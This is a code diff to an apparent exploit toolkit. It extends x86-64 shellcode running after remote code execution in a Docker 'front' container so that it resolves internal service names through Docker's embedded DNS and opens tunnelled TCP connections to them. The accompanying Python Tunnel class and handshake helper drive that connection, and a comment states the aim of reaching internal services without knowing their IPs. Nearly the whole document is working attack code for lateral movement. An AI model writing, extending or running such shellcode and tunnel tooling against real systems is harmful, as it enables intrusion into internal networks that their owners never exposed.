@@ -88,25 +88,112 @@ outer:
     mov esi, 4                 /* F_SETFL */
     xor edx, edx               /* clear O_NONBLOCK */
     syscall
-    /* handshake: [u32 ip(net)] [u16 port(net)] */
-    xor eax, eax               /* read */
+    /* handshake: [u8 name_len][name][u16 port(net)] -- resolve the Docker
+       service name over the embedded DNS (127.0.0.11) from inside front, so
+       the attacker never needs the victim's internal IPs or docker access. */
+    xor eax, eax               /* read name_len */
     mov edi, r15d
-    lea rsi, [rsp-0x300]
-    mov edx, 6
+    lea rsi, [rsp-0x600]
+    mov edx, 1
     syscall
-    cmp rax, 6
+    cmp rax, 1
     jne exit
-    mov eax, 41                /* socket */
+    movzx ecx, byte ptr [rsp-0x600]
+    test ecx, ecx
+    jz exit
+    cmp ecx, 16
+    ja exit
+    xor eax, eax               /* read the name */
+    mov edi, r15d
+    lea rsi, [rsp-0x5f0]
+    mov edx, ecx
+    syscall
+    movzx ecx, byte ptr [rsp-0x600]
+    cmp rax, rcx
+    jne exit
+    xor eax, eax               /* read the port (network order) */
+    mov edi, r15d
+    lea rsi, [rsp-0x640]
+    mov edx, 2
+    syscall
+    cmp rax, 2
+    jne exit
+
+    /* ---- build a DNS A query for the name ----------------------------- */
+    lea rdi, [rsp-0x700]
+    xor eax, eax
+    mov ecx, 8
+    cld
+    rep stosq
+    lea rdi, [rsp-0x700]
+    mov dword ptr [rdi], 0x00010000
+    mov dword ptr [rdi+4], 0x00000100
+    mov dword ptr [rdi+8], 0
+    movzx ecx, byte ptr [rsp-0x600]
+    mov byte ptr [rdi+12], cl
+    mov r8, rdi
+    lea r9, [rdi+13]
+    lea rsi, [rsp-0x5f0]
+    mov rdi, r9
+    rep movsb
+    mov byte ptr [rdi], 0
+    mov dword ptr [rdi+1], 0x01000100
+    lea r14, [rdi+5]
+    sub r14, r8                /* r14 = query length */
+
+    mov word ptr [rsp-0x680], 2
+    mov word ptr [rsp-0x67e], 0x3500       /* 127.0.0.11:53 */
+    mov dword ptr [rsp-0x67c], 0x0b00007f
+    mov qword ptr [rsp-0x678], 0
+
+    mov eax, 41                /* socket(AF_INET, SOCK_DGRAM) */
+    mov edi, 2
+    mov esi, 2
+    xor edx, edx
+    syscall
+    mov r12, rax
+    mov eax, 44                /* sendto */
+    mov edi, r12d
+    lea rsi, [rsp-0x700]
+    mov edx, r14d
+    xor r10d, r10d
+    lea r8, [rsp-0x680]
+    mov r9d, 16
+    syscall
+    mov eax, 45                /* recvfrom */
+    mov edi, r12d
+    lea rsi, [rsp-0x900]
+    mov edx, 512
+    xor r10d, r10d
+    xor r8d, r8d
+    xor r9d, r9d
+    syscall
+    mov r14, rax
+    mov eax, 3                 /* close(dns) */
+    mov edi, r12d
+    syscall
+    test r14, r14
+    jle dns_fail
+    movzx ecx, byte ptr [rsp-0x600]
+    lea rdx, [rcx+rcx+30]      /* docker echoes the name uncompressed */
+    mov rax, r14
+    sub rax, rdx
+    cmp rax, 4
+    jb dns_fail
+    lea rsi, [rsp-0x900]
+    add rsi, rdx
+    mov eax, dword ptr [rsi]   /* resolved IPv4 */
+    mov dword ptr [rsp-0x31c], eax
+
+    mov eax, 41                /* socket(AF_INET, SOCK_STREAM) */
     mov edi, 2
     mov esi, 1
     xor edx, edx
     syscall
     mov r13, rax
     mov word ptr [rsp-0x320], 2
-    mov ax, word ptr [rsp-0x2fc]
+    mov ax, word ptr [rsp-0x640]
     mov word ptr [rsp-0x31e], ax
-    mov eax, dword ptr [rsp-0x300]
-    mov dword ptr [rsp-0x31c], eax
     mov qword ptr [rsp-0x318], 0
     mov eax, 42                /* connect */
     mov edi, r13d
@@ -115,9 +202,12 @@ outer:
     syscall
     mov byte ptr [rsp-0x2e0], 0
     test rax, rax
-    jns conn_ok
+    jns send_status
     mov byte ptr [rsp-0x2e0], 0xff
-conn_ok:
+    jmp send_status
+dns_fail:
+    mov byte ptr [rsp-0x2e0], 0xff
+send_status:
     mov eax, 1                 /* write status byte */
     mov edi, r15d
     lea rsi, [rsp-0x2e0]
@@ -226,6 +316,15 @@ def _recvn(s, n, timeout=6):
     return b
 
 
+def name_handshake(name, port):
+    """Tunnel handshake: [u8 len][name][u16 port(net)]. The shellcode resolves
+    the name via the container's embedded DNS; no internal IP is needed."""
+    nb = name.encode() if isinstance(name, str) else name
+    if not 1 <= len(nb) <= 16:
+        raise ValueError("bad service name %r" % (name,))
+    return bytes([len(nb)]) + nb + struct.pack("!H", port)
+
+
 class Tunnel:
     """One in-process RCE; can open sequential target connections."""
 
@@ -244,13 +343,14 @@ class Tunnel:
         self.secret = _recvn(self.sB, 64).strip()
         self.cur = None
 
-    def connect(self, ip, port):
+    def connect(self, name, port):
+        """Connect (from inside front) to internal service <name>:<port>."""
         self.sB.settimeout(6)
-        self.sB.sendall(socket.inet_aton(ip) + struct.pack("!H", port))
+        self.sB.sendall(name_handshake(name, port))
         st = _recvn(self.sB, 1, 6)
         if st != b"\x00":
-            raise RuntimeError("connect to %s:%d failed (%r)" % (ip, port, st))
-        self.cur = (ip, port)
+            raise RuntimeError("connect to %s:%d failed (%r)" % (name, port, st))
+        self.cur = (name, port)
         return self
 
     def close_target(self):
@@ -328,6 +428,11 @@ def ensure_libc(version, path=None):
         or os.path.join(LIBDIR, "libc_v%d.so.6" % v)
     if os.path.exists(path) and os.path.getsize(path) > 0:
         return path
+    here = os.path.dirname(os.path.abspath(__file__))
+    for cand in ("libc.so.6", "libc_v%d.so.6" % v):
+        bundled = os.path.join(here, cand)
+        if os.path.exists(bundled) and os.path.getsize(bundled) > 0:
+            return bundled
     os.makedirs(os.path.dirname(path) or ".", exist_ok=True)
     name = find_container(v, "front")
     subprocess.check_call(
